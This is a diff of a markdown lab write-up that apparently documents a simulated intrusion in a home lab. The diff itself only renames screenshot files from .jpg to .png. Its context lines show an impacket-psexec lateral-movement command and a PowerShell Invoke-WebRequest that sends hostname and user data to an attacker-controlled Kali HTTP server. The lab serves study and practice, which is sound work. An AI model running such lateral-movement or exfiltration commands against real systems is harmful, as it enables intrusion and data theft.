@@ -66,7 +66,7 @@ From Kali Linux, I used the new `sysadmin_backup` account to run `hostname` remo
 impacket-psexec sysadmin_backup:<password>@192.168.56.102 "hostname"
 ```
 
-![Impacket PsExec](screenshots/06-Lateral-Movement-Impacket-PsExec.jpg)
+![Impacket PsExec](screenshots/06-Lateral-Movement-Impacket-PsExec.png)
 
 ### 4. Simulated Data Exfiltration
 I tried a fake DNS lookup (`nslookup.exe`) and then sent basic host info (`DESKTOP-V9F665T`, user `sysadmin_backup`) to a Python HTTP server running on Kali port `8080`:
@@ -77,7 +77,7 @@ Invoke-WebRequest -Uri "[http://192.168.56.103:8080/?host=$env:COMPUTERNAME&user
 
 The first request to `/exfil` returned `404`, and the request to `/` succeeded with `200 OK` at `14:17:40 IST` (`08:47:40 GMT`).
 
-![Kali HTTP Logs](screenshots/07-Exfil-Kali-HTTP-Server-Logs.jpg)
+![Kali HTTP Logs](screenshots/07-Exfil-Kali-HTTP-Server-Logs.png)
 
 ![Windows 200 OK](screenshots/08-Exfil-Windows-HTTP-200.png)
 
